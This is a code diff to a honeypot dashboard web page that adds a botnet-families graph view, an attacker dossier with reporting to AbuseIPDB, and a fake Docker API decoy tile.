@@ -268,6 +268,32 @@ header .wrap{display:flex;flex-wrap:wrap;align-items:center;justify-content:spac
 </section>
 
 <style>
+.fams{display:grid;grid-template-columns:repeat(auto-fill,minmax(min(100%,360px),1fr));gap:12px}
+.fam{background:#0b0912;border:1px solid var(--line);padding:14px;display:flex;flex-direction:column;gap:8px}
+.fam .top{display:flex;justify-content:space-between;gap:8px;align-items:baseline}
+.fam b{font-size:18px;color:var(--ink)}
+.fam .tag{font-size:12px;color:#07060b;background:#ff5ac8;padding:1px 7px;white-space:nowrap}
+.fam svg{width:100%;height:auto;display:block;background:radial-gradient(circle at 50% 50%,#ff5ac814,#0000 60%)}
+.fam .meta{font-size:13px;color:var(--dim)}
+.fam .tr{display:grid;grid-template-columns:minmax(0,1fr) auto;gap:8px;font-size:13px;border-top:1px solid var(--line);padding-top:6px}
+.fam .tr code{display:block;font:12px "JetBrains Mono",monospace;color:#ff9ee0;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.fam .tr span:last-child{color:var(--dim);font:12px "JetBrains Mono",monospace}
+.tchips{display:flex;flex-wrap:wrap;gap:6px}
+.tchip{font:12px "JetBrains Mono",monospace;padding:2px 8px;border:1px solid var(--r,var(--line));color:var(--ink);background:#100d18;margin:0;min-height:0;clip-path:none}
+button.tchip{cursor:pointer}
+button.tchip:hover,button.tchip:focus-visible{background:#1c1728}
+[data-ip]{cursor:pointer}
+.card[data-ip]:hover,.card[data-ip]:focus-visible{outline:1px solid var(--r);outline-offset:2px}
+.feed [data-ip]:hover{background:#18f0ff10}
+</style>
+<section class="wrap" id="famBox" hidden style="padding-bottom:16px">
+  <div class="box">
+    <div class="sub"><h2>Botnet <em>families</em></h2><span class="small">Different addresses, same dropper, same passwords, same script: one crew.</span></div>
+    <div class="fams" id="fams"></div>
+  </div>
+</section>
+
+<style>
 .tabs{display:flex;gap:8px;flex-wrap:wrap}
 .tabs button,.dl{margin:0;min-height:40px;padding:6px 14px;font-size:14px;background:#0b0912;color:var(--ink);border:1px solid var(--line);clip-path:none}
 .tabs button[aria-pressed=true]{border-color:var(--cy);color:var(--cy)}
@@ -382,6 +408,47 @@ button:focus-visible,textarea:focus-visible{outline:2px solid var(--yl);outline-
   </details>
 </section>
 
+<style>
+.dos{position:fixed;inset:0;z-index:20;background:#07060bdd;backdrop-filter:blur(3px);overflow-y:auto;padding:24px 12px}
+.dosIn{max-width:980px;margin:0 auto;background:var(--panel);border:1px solid var(--r,var(--cy));box-shadow:0 0 40px color-mix(in srgb,var(--r,var(--cy)) 25%,#0000);padding:20px;position:relative}
+.dosIn .hd{display:grid;grid-template-columns:auto minmax(0,1fr) auto;gap:16px;align-items:start}
+.dosIn .hd pre{color:var(--r);font-size:13px}
+.dosIn h3{margin:0;font-size:clamp(22px,3vw,30px);line-height:1.1}
+.dosIn .kind{margin:0 0 6px}
+.dosIn .x{margin:0;min-height:40px;padding:6px 14px;font-size:14px;background:#0b0912;color:var(--ink);border:1px solid var(--line);clip-path:none}
+.dstats{display:grid;grid-template-columns:repeat(auto-fit,minmax(120px,1fr));gap:8px;margin:16px 0}
+.dstats div{background:#0b0912;border:1px solid var(--line);padding:8px 10px;font-size:12px;color:var(--dim)}
+.dstats strong{display:block;font-size:18px;color:var(--ink)}
+.dflags{display:flex;flex-wrap:wrap;gap:8px;margin-bottom:14px}
+.dflag{font-size:13px;padding:3px 10px;border:1px solid var(--line);background:#0b0912}
+.dflag.red{border-color:var(--rd);color:var(--rd)}.dflag.yl{border-color:var(--yl);color:var(--yl)}.dflag.pk{border-color:#ff5ac8;color:#ff5ac8}.dflag.gr{border-color:#39ff88;color:#39ff88}
+.dgrid{display:grid;grid-template-columns:repeat(auto-fit,minmax(min(100%,280px),1fr));gap:12px}
+.dgrid section{background:#0b0912;border:1px solid var(--line);padding:12px;min-width:0}
+.dgrid h4{margin:0 0 8px;font-size:14px;color:var(--dim);font-weight:600}
+.dtl{list-style:none;margin:0;padding:0;max-height:300px;overflow-y:auto;font-size:13px}
+.dtl li{display:grid;grid-template-columns:118px minmax(0,1fr);gap:8px;padding:3px 0;border-bottom:1px solid #1c1728}
+.dtl time{font:12px "JetBrains Mono",monospace;color:var(--dim);white-space:nowrap}
+.dterm{font:12px/1.5 "JetBrains Mono",monospace;background:#030207;color:#9fb3c8;padding:10px;max-height:300px;overflow:auto;white-space:pre-wrap;overflow-wrap:anywhere;margin:0}
+.dterm .pw{color:var(--yl)}
+.dabuse{margin-top:12px;border:1px solid var(--line);background:#0b0912;padding:12px}
+.dabuse p{margin:6px 0;font-size:14px}
+.dabuse .cm{font:13px "JetBrains Mono",monospace;color:#9fb3c8;background:#030207;padding:8px 10px}
+.dacts{display:flex;flex-wrap:wrap;gap:8px;margin-top:10px}
+.dacts button{margin:0;min-height:40px;padding:6px 14px;font-size:14px;clip-path:none}
+.dacts button.sec{background:#0b0912;color:var(--ink);border:1px solid var(--line)}
+.dacts button:disabled{opacity:.5;cursor:not-allowed}
+#dosMsg{font-size:13px;color:var(--dim);margin-top:8px;min-height:1.2em}
+@media print{
+  body>*:not(#dos){display:none!important}body::after{display:none}
+  body{background:#fff;color:#000}
+  .dos{position:static;background:none;backdrop-filter:none;padding:0;overflow:visible}
+  .dosIn{box-shadow:none;border:1px solid #000;background:#fff;color:#000}
+  .dosIn *{color:#000!important;background:#fff!important;border-color:#999!important;max-height:none!important}
+  .dosIn .x,.dacts{display:none!important}
+}
+</style>
+<div class="dos" id="dos" hidden role="dialog" aria-modal="true" aria-labelledby="dosName"><div class="dosIn" id="dosIn"></div></div>
+
 <script src="https://cdnjs.cloudflare.com/ajax/libs/three.js/r128/three.min.js"></script>
 <script>
 {
@@ -461,6 +528,7 @@ const line=e=>{
   const st=Math.min(3,Math.max(1,+e.stage||1));
   const d=document.createElement('div');
   const t=e.t?new Date(e.t):new Date();
+  if(!PUBLIC&&e.ip)d.dataset.ip=e.ip;
   d.innerHTML=`<span class="t">${t.toLocaleTimeString('en-GB')}</span> <span class="s${st}">[${ST[st-1][0]}]</span> <span class="ip">${esc(e.ip)}</span> ${esc(e.country)} · ${esc(e.msg)}`;
   feed.prepend(d);while(feed.children.length>40)feed.lastChild.remove();
 };
@@ -589,7 +657,7 @@ let B=null,WALLS=null,BOSSES=[],wallTab='current',PUBLIC=false;
 const ago=t=>{const d=(Date.now()-Date.parse(t))/1e3;return d<90?'just now':d<5400?Math.round(d/60)+' min ago':d<129600?Math.round(d/3600)+' h ago':Math.round(d/86400)+' days ago'};
 const dur=s=>s>=3600?(s/3600).toFixed(1)+' h':Math.round(s/60)+' min';
 const initials=n=>n.split(' ').map(w=>w[0]).join('').slice(0,2);
-const cardHTML=(c,extra='')=>`<article class="card rar-${c.rarity}">
+const cardHTML=(c,extra='')=>`<article class="card rar-${c.rarity}"${PUBLIC?'':` data-ip="${esc(c.ip)}" tabindex="0" title="Open the dossier"`}>
     <div class="top"><b>${esc(c.name)}</b><span class="tag">${esc(c.rarity)}</span></div>
     ${(sp=>sp?`<pre class="ascii" style="color:var(--r)" aria-hidden="true">${esc(sp.join('\n'))}</pre>`:'')(SPRITE[c.speciesId||((B&&B.species.find(x=>x.name===c.species))||{}).id])}
     <div class="meta">${esc(c.species)} · ${esc(c.country||'Unknown')} · <span class="mono">${esc(c.ip)}</span></div>
@@ -713,7 +781,7 @@ const SPRITE={
   miner:['  _/\\  ',' |XMR| ','  \\/   '],botnet:[' o-o-o ',' |\\|/| ',' o-o-o '],sleeper:[' (-_-) ',' Zz z  ','_|__|_ '],
   crawler:[' /\\_/\\ ','(o . o)',' >~~~< '],dropper:['  |    ',' \\|/   ','  v .sh'],recon:[' (@ @) ','  |=|  ',' / | \\ '],
   hammer:['  ___  ',' |___|=','   |   '],aiop:[' <[o]> ','{~LLM~}',' /|||\\ '],
-  llmjacker:[' [GPU] ',' |$$$| ',' <-^-> '],raider:[' {:::} ',' {:::} ',' \\___/ '],sprayer:[' :::: ',' |##|  ',' |__|  '],knocker:['  ___  ',' |[.]| ',' |_k_| ']};
+  llmjacker:[' [GPU] ',' |$$$| ',' <-^-> '],hijacker:['  ## .  ',' ##### =',' \\___/  '],raider:[' {:::} ',' {:::} ',' \\___/ '],sprayer:[' :::: ',' |##|  ',' |__|  '],knocker:['  ___  ',' |[.]| ',' |_k_| ']};
 const DECOY=[
   ['ssh','AI shell','SHELL_PORT',['>_____ ','|>_ AI|','|_____|'],'sessions','commands'],
   ['telnet','IoT router','TELNET_PORT',[' ||||  ','[o o o]','[_____]'],'logins','commands'],
@@ -723,7 +791,8 @@ const DECOY=[
   ['bait','Bait files','8088',[' .env ','[*key*]','  ``  '],'grabbed',''],
   ['es','Elasticsearch','9200',[' ____ ','(____)','(____)'],'notes & deletes','requests'],
   ['eth','Ethereum','8545',['  /\\  ',' <()> ','  \\/  '],'heists','calls'],
-  ['redis','Redis','6379',[' /--\\ ','|cube|',' \\--/ '],'tricks','commands']];
+  ['redis','Redis','6379',[' /--\\ ','|cube|',' \\--/ '],'tricks','commands'],
+  ['docker','Docker API','2375',['  ## .  ',' ##### =',' \\___/  '],'hijack attempts','requests']];
 const AITRAP=[
   ['ollama','Free GPU (Ollama)','11434',[' [GPU] ','|~~~~~|',' 0.5w/s'],'stolen prompts','requests'],
   ['gateway','Bait AI key','8088',[' sk-proj ','[*****]=>',' /v1/ x '],'key uses','requests'],
@@ -734,7 +803,7 @@ const AITRAP=[
   ['aiop','AI at the keyboard','SHELL_PORT',[' [o o] ','-|LLM|-','  |_|  '],'agents spotted','']];
 const ROBOT=['  [=====]  ',' |[o] [o]| ',' |  ___  | ',' |_|LLM|_| ','  /|   |\\  '];
 const SKULL=['  .----.  ',' / x  x \\ ','|   /\\   |',' \\ |==| / ','  `----`  '];
-let DEC=null;
+let DEC=null,LIVE=false;
 const drawDecoys=()=>{
   if(!DEC)return;$('decoyBox').hidden=false;$('aiBox').hidden=false;
   const tiles=L=>L.map(([id,name,port,art,bigL,hitL])=>{
@@ -744,6 +813,109 @@ const drawDecoys=()=>{
     return `<div class="dc${hot?' hot':''}${off?' off':''}"><pre aria-hidden="true">${esc(art.join('\n'))}</pre><b><i></i>${esc(name)}</b><div class="n">${main}</div><div class="s">${sub}</div></div>`}).join('');
   $('decoys').innerHTML=tiles(DECOY);$('aitraps').innerHTML=tiles(AITRAP);
 };
+/* ---------- botnet families ---------- */
+let FAM=null;
+const RC={common:'#8a93a8',uncommon:'#39ff88',rare:'#3aa0ff',epic:'#b46bff',legendary:'#ffb02e'};
+const famSVG=f=>{
+  const W=340,H=170,cx=W/2,cy=H/2,ms=(f.members||[]).slice(0,28),tr=(f.traits||[]).slice(0,4);
+  let s=`<svg viewBox="0 0 ${W} ${H}" role="img" aria-label="${esc(f.name)}: ${f.size} attackers linked by ${tr.length} shared traits">`;
+  const tp=tr.map((t,i)=>{const a=-Math.PI/2+.2+(i+.5)*2*Math.PI/Math.max(1,tr.length)-Math.PI/Math.max(1,ms.length);return[cx+Math.cos(a)*34,cy+Math.sin(a)*30]});
+  ms.forEach((m,i)=>{const a=i*2*Math.PI/ms.length-Math.PI/2+.2,x=cx+Math.cos(a)*(118+(i%2)*14),y=cy+Math.sin(a)*(58+(i%2)*8),c=RC[m.rarity]||'#8a93a8',t=tp[Math.floor(i*tp.length/ms.length)]||[cx,cy];
+    s+=`<line x1="${t[0].toFixed(1)}" y1="${t[1].toFixed(1)}" x2="${x.toFixed(1)}" y2="${y.toFixed(1)}" stroke="${c}" stroke-opacity=".35"/>`+
+       `<circle cx="${x.toFixed(1)}" cy="${y.toFixed(1)}" r="5" fill="${c}" style="filter:drop-shadow(0 0 4px ${c})"><title>${esc(m.name||m.ip)}</title></circle>`});
+  tp.forEach((p,i)=>{s+=`<line x1="${cx}" y1="${cy}" x2="${p[0].toFixed(1)}" y2="${p[1].toFixed(1)}" stroke="#ff5ac8" stroke-opacity=".6"/>`+
+    `<rect x="${(p[0]-5).toFixed(1)}" y="${(p[1]-5).toFixed(1)}" width="10" height="10" fill="#07060b" stroke="#ff5ac8" transform="rotate(45 ${p[0].toFixed(1)} ${p[1].toFixed(1)})"><title>${esc(tr[i].label)}</title></rect>`});
+  s+=`<polygon points="${[0,1,2,3,4,5].map(k=>{const a=Math.PI/6+k*Math.PI/3;return(cx+Math.cos(a)*17).toFixed(1)+','+(cy+Math.sin(a)*17).toFixed(1)}).join(' ')}" fill="#ff5ac8" style="filter:drop-shadow(0 0 8px #ff5ac8)"/>`+
+     `<text x="${cx}" y="${cy+4}" text-anchor="middle" font-family="Chakra Petch,sans-serif" font-weight="700" font-size="12" fill="#07060b">${esc(initials(f.name))}</text></svg>`;
+  return s;
+};
+const drawFamilies=()=>{
+  if(!FAM)return;$('famBox').hidden=false;
+  $('fams').innerHTML=FAM.length?FAM.map(f=>`<article class="fam">
+    <div class="top"><b>${esc(f.name)}</b><span class="tag">${it(f.size)} attackers</span></div>
+    ${famSVG(f)}
+    <div class="meta">${it(f.countries)} ${f.countries===1?'country':'countries'} · active since ${ago(f.first)} · last seen ${ago(f.last)}</div>
+    ${(f.traits||[]).map(t=>`<div class="tr"><span>${esc(t.label)}${t.value?`<code>${esc(t.value)}</code>`:''}</span><span>×${it(t.n)}</span></div>`).join('')}
+    <div class="tchips">${(f.members||[]).slice(0,8).map(m=>PUBLIC?`<span class="tchip" style="--r:${RC[m.rarity]}">${esc(m.ip)}</span>`
+      :`<button type="button" class="tchip" style="--r:${RC[m.rarity]}" data-ip="${esc(m.ip)}" title="${esc(m.name)}">${esc(m.ip)}</button>`).join('')}${f.size>8?`<span class="tchip">+${it(f.size-8)}</span>`:''}</div>
+  </article>`).join(''):'<p class="empty">No families yet: they show up when two attackers share a dropper, a rare password, a script or an image.</p>';
+};
+
+/* ---------- attacker dossier ---------- */
+let DOS=null,dosBack=null;
+const demoDossier=ip=>{
+  const all=[...(B&&B.cards||[]),...Object.values(B&&B.trophies||{})],c=all.find(x=>x.ip===ip);
+  const fm=(FAM||[]).find(f=>(f.members||[]).some(m=>m.ip===ip));
+  const base=c||{name:'Unknown attacker',species:'Door Knocker',speciesId:'knocker',rarity:'common',country:'Unknown',ip,tarpitSec:0,logins:0,cmds:0,passwords:[],sample:[],first:new Date().toISOString(),last:new Date().toISOString()};
+  const sid=base.speciesId||((B&&B.species.find(x=>x.name===base.species))||{}).id||'knocker',t0=Date.parse(base.first)||Date.now();
+  const tl=[];let k=0;const at=()=>new Date(t0+(k++)*47000).toISOString();
+  if(base.tarpitSec)tl.push({t:at(),msg:`trapped in the fake SSH banner for ${dur(base.tarpitSec)}`});
+  (base.passwords||[]).forEach(p=>tl.push({t:at(),msg:'tries login '+p}));
+  if(base.cmds)tl.push({t:at(),msg:'got into the fake shell'});
+  (base.sample||[]).forEach(x=>tl.push({t:at(),msg:'$ '+x}));
+  tl.push({t:at(),msg:'banned on every port'});
+  const cat={miner:['Hacking','Exploited Host'],botnet:['Hacking','Exploited Host'],dropper:['Hacking'],hijacker:['Hacking','Exploited Host'],hammer:['Brute-Force','Web App Attack'],secrets:['Web App Attack'],crawler:['Bad Web Bot']}[sid]||['Hacking'];
+  const cats=[...new Set([...(base.logins?['Brute-Force','SSH']:base.tarpitSec?['Port Scan','SSH']:[]),...cat])];
+  return {...base,speciesId:sid,traps:base.tarpitSec?3:0,timeline:tl.reverse(),commands:base.sample||[],hosts:(base.sample||[]).some(x=>/\[link\]/.test(x))?['[link]']:[],images:[],tags:[base.species],
+    banned:true,reported:'',abuseScore:0,node:'Demo',family:fm?{name:fm.name,size:fm.size,peers:fm.members.map(m=>m.ip).filter(x=>x!==ip).slice(0,12)}:null,
+    abuse:{enabled:true,demo:true,categories:cats,comment:`Honeypot (ATLAS//ICE): ${base.logins?`SSH brute force (${base.logins} login attempts); `:''}${base.cmds?`${base.cmds} commands in a honeypot; `:''}${esc(base.species).toLowerCase()} behaviour.`}};
+};
+const reportText=d=>[`ATLAS//ICE dossier · ${d.name}`,`IP: ${d.ip} · ${d.country||'Unknown'}`,`Species: ${d.species} (${d.rarity})`,`First seen: ${d.first} · last seen: ${d.last}`,
+  `Tarpit: ${d.tarpitSec?dur(d.tarpitSec):'–'} · logins: ${d.logins} · commands: ${d.cmds}`,d.family?`Family: ${d.family.name} (${d.family.size} attackers)`:'',
+  (d.passwords||[]).length?`Credentials tried:\n  ${d.passwords.join('\n  ')}`:'',(d.commands||[]).length?`Commands:\n  ${d.commands.join('\n  ')}`:'',
+  (d.hosts||[]).length?`Download hosts: ${d.hosts.join(', ')}`:'',`Timeline (newest first):\n  ${(d.timeline||[]).map(x=>x.t.replace('T',' ').slice(0,19)+'  '+x.msg).join('\n  ')}`].filter(Boolean).join('\n');
+const drawDossier=d=>{
+  const r=RC[d.rarity]||'var(--cy)',sp=SPRITE[d.speciesId];
+  const el=$('dosIn');el.style.setProperty('--r',r);
+  const ab=d.abuse||{};
+  el.innerHTML=`<div class="hd">${sp?`<pre class="ascii" aria-hidden="true">${esc(sp.join('\n'))}</pre>`:'<span></span>'}
+    <div><p class="kind">Attacker dossier · ${esc(d.node||'')}</p><h3 id="dosName">${esc(d.name)}</h3>
+    <div class="meta" style="color:var(--dim);font-size:14px">${esc(d.species)} · <span style="color:${r}">${esc(d.rarity)}</span> · ${esc(d.country||'Unknown')} · <span class="mono">${esc(d.ip)}</span></div></div>
+    <button type="button" class="x" id="dosX">Close</button></div>
+    <div class="dstats"><div><strong>${d.tarpitSec?dur(d.tarpitSec):'–'}</strong>in the tarpit</div><div><strong>${it(d.logins)}</strong>login attempts</div><div><strong>${it(d.cmds)}</strong>commands</div>
+    <div><strong>${it((d.timeline||[]).length)}</strong>events</div><div><strong>${ago(d.first)}</strong>first seen</div><div><strong>${ago(d.last)}</strong>last seen</div></div>
+    <div class="dflags">${d.banned?'<span class="dflag red">Banned on every port</span>':''}${d.reported?`<span class="dflag gr">Reported to AbuseIPDB ${ago(d.reported)}${d.abuseScore?` · confidence ${d.abuseScore}%`:''}</span>`:''}
+    ${d.family?`<span class="dflag pk">Family: ${esc(d.family.name)} · ${it(d.family.size)} attackers</span>`:''}${(d.tags||[]).filter(t=>t!==d.species).map(t=>`<span class="dflag">${esc(t)}</span>`).join('')}${d.client?`<span class="dflag">${esc(d.client)}</span>`:''}</div>
+    <div class="dgrid">
+      <section><h4>Timeline</h4><ul class="dtl">${(d.timeline||[]).map(x=>`<li><time datetime="${esc(x.t)}">${esc(new Date(x.t).toLocaleString('en-GB',{month:'short',day:'numeric',hour:'2-digit',minute:'2-digit'}))}</time><span>${esc(x.msg)}</span></li>`).join('')||'<li><span></span><span>Nothing recorded yet.</span></li>'}</ul></section>
+      <section><h4>What it typed</h4><pre class="dterm">${(d.passwords||[]).map(p=>`<span class="pw">login ${esc(p)}</span>`).join('\n')}${(d.passwords||[]).length&&(d.commands||[]).length?'\n':''}${(d.commands||[]).map(c=>'$ '+esc(c)).join('\n')||((d.passwords||[]).length?'':'(nothing: it never got past the tarpit)')}</pre>
+      ${(d.hosts||[]).length||(d.images||[]).length?`<h4 style="margin-top:10px">Downloads from</h4><div class="tchips">${[...(d.hosts||[]),...(d.images||[]).map(i=>'image '+i)].map(h=>`<span class="tchip">${esc(h)}</span>`).join('')}</div>`:''}
+      ${d.family&&d.family.peers.length?`<h4 style="margin-top:10px">Same family</h4><div class="tchips">${d.family.peers.map(p=>`<button type="button" class="tchip" data-ip="${esc(p)}">${esc(p)}</button>`).join('')}</div>`:''}</section>
+    </div>
+    <div class="dabuse"><h4 style="margin:0 0 4px;font-size:14px;color:var(--dim)">Report</h4>
+      <div class="tchips" style="align-items:center"><span style="font-size:14px">AbuseIPDB categories:</span>${(ab.categories||[]).map(c=>`<span class="tchip">${esc(c)}</span>`).join('')}</div>
+      <p class="cm">${esc(ab.comment||'')}</p>
+      <div class="dacts"><button type="button" id="dosRep" ${!ab.enabled||d.reported&&Date.now()-Date.parse(d.reported)<16*60000?'disabled':''}>${d.reported?'Report again':'Report to AbuseIPDB'}</button>
+      <button type="button" class="sec" id="dosCopy">Copy as text</button><button type="button" class="sec" id="dosPrint">Print / save as PDF</button></div>
+      <div id="dosMsg" role="status">${ab.enabled?'The comment names no host of yours and quotes nothing the attacker typed.':'Set ABUSEIPDB_KEY (sudo atlas-ice reconfigure) to report from here.'}</div></div>`;
+};
+const openDossier=async ip=>{
+  if(PUBLIC||!ip)return;
+  dosBack=document.activeElement;
+  let d=null;
+  if(LIVE){try{const r=await fetch('api/dossier?ip='+encodeURIComponent(ip),{cache:'no-store'});if(r.ok)d=await r.json()}catch{}}
+  if(!d)d=demoDossier(ip);
+  DOS=d;drawDossier(d);$('dos').hidden=false;document.body.style.overflow='hidden';$('dosX').focus();
+};
+const closeDossier=()=>{$('dos').hidden=true;document.body.style.overflow='';DOS=null;if(dosBack&&dosBack.focus)dosBack.focus()};
+document.addEventListener('click',async e=>{
+  if(e.target.id==='dos'||e.target.id==='dosX')return closeDossier();
+  if(e.target.id==='dosPrint')return print();
+  if(e.target.id==='dosCopy'&&DOS){try{await navigator.clipboard.writeText(reportText(DOS));$('dosMsg').textContent='Copied.'}catch{$('dosMsg').textContent='Copy failed: select the text by hand.'}return}
+  if(e.target.id==='dosRep'&&DOS){
+    const b=e.target;b.disabled=true;$('dosMsg').textContent='Sending…';
+    if(DOS.abuse&&DOS.abuse.demo){$('dosMsg').textContent='Demo mode: nothing was sent.';return}
+    try{const r=await fetch('api/report',{method:'POST',headers:{'content-type':'application/json','X-Atlas':'1'},body:JSON.stringify({ip:DOS.ip})}),j=await r.json();
+      if(!r.ok)throw new Error(j.error||'failed');$('dosMsg').textContent=`Reported. AbuseIPDB confidence for this address: ${j.score}%.`}
+    catch(err){$('dosMsg').textContent='Not sent: '+err.message;b.disabled=false}
+    return}
+  const t=e.target.closest('[data-ip]');if(t&&!e.target.closest('a'))openDossier(t.dataset.ip);
+});
+document.addEventListener('keydown',e=>{
+  if(e.key==='Escape'&&!$('dos').hidden)closeDossier();
+  if((e.key==='Enter'||e.key===' ')&&e.target.matches&&e.target.matches('article[data-ip]')){e.preventDefault();openDossier(e.target.dataset.ip)}
+});
+
 const boot=()=>{
   let seen=false;try{seen=sessionStorage.getItem('atlas-boot')}catch{}
   if(seen||matchMedia('(prefers-reduced-motion:reduce)').matches)return;
@@ -777,7 +949,7 @@ const demo=()=>{
   const now=Date.now(),wk=new Date(now+(3*24+7)*36e5).toISOString();
   G={xp:4900,level:0,levelStart:0,levelNext:0,rank:'',streak:12,today:{tarpit:612,shell:340,bans:225,countries:40,lures:410,streak:50,bonus:150},weekEnds:wk,
     ranks:[{lv:1,name:'Script Kiddie Hunter'},{lv:4,name:'Packet Ghoul'},{lv:7,name:'Ghost Operator'},{lv:10,name:'ICE Architect'},{lv:15,name:'Black Ice'}],
-    achievements:[['first_blood','First blood','Your very first ban',1,1],['hourglass','Hourglass','A bot stuck in the tarpit for 6+ hours',1,1],['quicksand','Quicksand','A bot stuck in the tarpit for 24 hours',0,1],['bait','Took the bait','Someone read bank_credentials.txt',1,1],['not_today','Not today','Prompt injection blocked by the AI shell',0,1],['explorer','Explorer','Attacks from 10 countries',10,10],['globetrotter','Globetrotter','Attacks from 30 countries',23,30],['night_shift','Night shift','100 attacks between 3 and 6 am',64,100],['week_streak','Always on','A 7-day streak',7,7],['chatterbox','Chatterbox','500 commands typed in the fake shell',318,500],['iron_curtain','Iron curtain','100 IPs banned',100,100],['wall_of_ice','Wall of ice','1,000 IPs banned',412,1000],['stolen_time','Stolen time','1,000 hours wasted by bots',318,1000],['boss_fight','Boss fight','A human typed in the fake shell',1,1],['zoologist','Zoologist','8 species in the bestiary',10,8],['ransom_collector','Ransom collector','5 ransom notes left in the fake databases',6,5],['rabbit_hole','Rabbit hole','A crawler read 1,000 junk pages in the maze',1000,1000],['rogue_ai','Rogue AI','An AI agent called the fake MCP tools',1,1],['heist_foiled','Heist foiled','A bot tried to drain the fake wallet',1,1],['machine_spotted','Machine spotted','An AI agent attacking the server was unmasked',3,1],['token_furnace','Token furnace','An AI agent went 25 steps down the token burner',37,25],['gpu_heist','GPU heist','Someone tried to steal the fake GPU or the bait AI key',27,1]].map(([id,name,desc,p,t])=>({id,name,desc,progress:p,target:t,unlocked:p>=t})),
+    achievements:[['first_blood','First blood','Your very first ban',1,1],['hourglass','Hourglass','A bot stuck in the tarpit for 6+ hours',1,1],['quicksand','Quicksand','A bot stuck in the tarpit for 24 hours',0,1],['bait','Took the bait','Someone read bank_credentials.txt',1,1],['not_today','Not today','Prompt injection blocked by the AI shell',0,1],['explorer','Explorer','Attacks from 10 countries',10,10],['globetrotter','Globetrotter','Attacks from 30 countries',23,30],['night_shift','Night shift','100 attacks between 3 and 6 am',64,100],['week_streak','Always on','A 7-day streak',7,7],['chatterbox','Chatterbox','500 commands typed in the fake shell',318,500],['iron_curtain','Iron curtain','100 IPs banned',100,100],['wall_of_ice','Wall of ice','1,000 IPs banned',412,1000],['stolen_time','Stolen time','1,000 hours wasted by bots',318,1000],['boss_fight','Boss fight','A human typed in the fake shell',1,1],['zoologist','Zoologist','8 species in the bestiary',10,8],['ransom_collector','Ransom collector','5 ransom notes left in the fake databases',6,5],['rabbit_hole','Rabbit hole','A crawler read 1,000 junk pages in the maze',1000,1000],['rogue_ai','Rogue AI','An AI agent called the fake MCP tools',1,1],['heist_foiled','Heist foiled','A bot tried to drain the fake wallet',1,1],['machine_spotted','Machine spotted','An AI agent attacking the server was unmasked',3,1],['token_furnace','Token furnace','An AI agent went 25 steps down the token burner',37,25],['whale_watcher','Whale watcher','Someone tried to run a container on the fake Docker',6,1],['gpu_heist','GPU heist','Someone tried to steal the fake GPU or the bait AI key',27,1]].map(([id,name,desc,p,t])=>({id,name,desc,progress:p,target:t,unlocked:p>=t})),
     challenges:[{id:'trap',name:'Trap 500 bots',unit:'',target:500,progress:342,reward:400,done:false},{id:'waste',name:'Waste 48 hours of bot time',unit:'h',target:48,progress:31,reward:300,done:false},{id:'countries',name:'Attacks from 15 countries',unit:'',target:15,progress:15,reward:200,done:true}],
     unlocks:[{id:'neon',kind:'theme',name:'Cyan neon',lv:1,color:'#18f0ff'},{id:'blood',kind:'theme',name:'Synthetic blood',lv:2,color:'#ff2a5f'},{id:'acid',kind:'theme',name:'Acid',lv:4,color:'#f6ff3a'},{id:'holo',kind:'theme',name:'Holographic',lv:8,color:'#b46bff'},{id:'phosphor',kind:'theme',name:'Green phosphor',lv:10,color:'#39ff88'},{id:'wire',kind:'globe',name:'Wireframe',lv:1},{id:'hologlobe',kind:'globe',name:'Holographic',lv:6},{id:'click',kind:'sound',name:'Terminal click',lv:3},{id:'alarm',kind:'sound',name:'ICE alarm',lv:8},{id:'glitch',kind:'effect',name:'Glitch on bans',lv:5},{id:'crt',kind:'effect',name:'CRT curvature',lv:9}]};
   const gain=(src,n)=>{const before=G.level;G.xp+=n;G.today[src]=(G.today[src]||0)+n;G.level=lvOf(G.xp);G.levelStart=LS(G.level);G.levelNext=LS(G.level+1);
@@ -786,7 +958,7 @@ const demo=()=>{
   {const to=Math.floor(now/1000),from=to-7*86400,E=[];for(let k=0;k<2200;k++){const cc=pick(),r=Math.random(),t=from+Math.floor(Math.random()*7*86400);E.push([t,C[cc][1]+(Math.random()-.5)*8,C[cc][2]+(Math.random()-.5)*10,r<.62?1:r<.85?2:3])}
    E.sort((a,b)=>a[0]-b[0]);TLD={from,to,events:E}}
   const T0=(name,species,rarity,country,ip,tarpitSec,logins,cmds,passwords,sample,days)=>({name,species,rarity,country,ip,tarpitSec,logins,cmds,passwords,sample,first:new Date(now-864e5*(days+1)).toISOString(),last:new Date(now-864e5*days).toISOString(),won:new Date(now-864e5*days).toISOString()});
-  B={species:[['aiop','AI Operator','legendary','An autonomous AI agent attacking the server',3],['human','Human Operator','legendary','A real person typing by hand',1],['agent','Rogue Agent','legendary','An AI agent trying the fake MCP tools',2],['ransom','Ransomer','epic','Leaves ransom notes in empty databases',6],['heist','Heist Crew','epic','Tried to drain an unlocked wallet',3],['prompt','Prompt Whisperer','epic','Tried to talk the AI out of its role',0],['eraser','Trace Eraser','rare','Covers its tracks',4],['squatter','Squatter','rare','Wants to move in for good',9],['thief','Credential Thief','rare','Goes straight for passwords and keys',17],['secrets','Secret Hunter','rare','Went looking for .env files and keys',44],['llmjacker','LLMjacker','rare','Steals AI compute or AI keys',27],['raider','Vector Raider','rare','Dumps AI vector databases',5],['miner','Crypto Miner','uncommon','Wants your CPU for monero',38],['botnet','Botnet Recruiter','uncommon','Signs your server up for a botnet',51],['sleeper','Tarpit Sleeper','uncommon','Waited over an hour for an SSH banner',73],['crawler','Maze Crawler','uncommon','Lost in the infinite archive',29],['dropper','Dropper','common','Downloads something and runs it',96],['recon','Recon Drone','common','Checks what it broke into',140],['hammer','Login Hammer','common','Hammers WordPress logins',85],['sprayer','Password Sprayer','common','Tries password after password',0],['knocker','Door Knocker','common','Knocked once and got stuck',612]].map(([id,name,rarity,desc,count])=>({id,name,rarity,desc,count,found:count>0})),
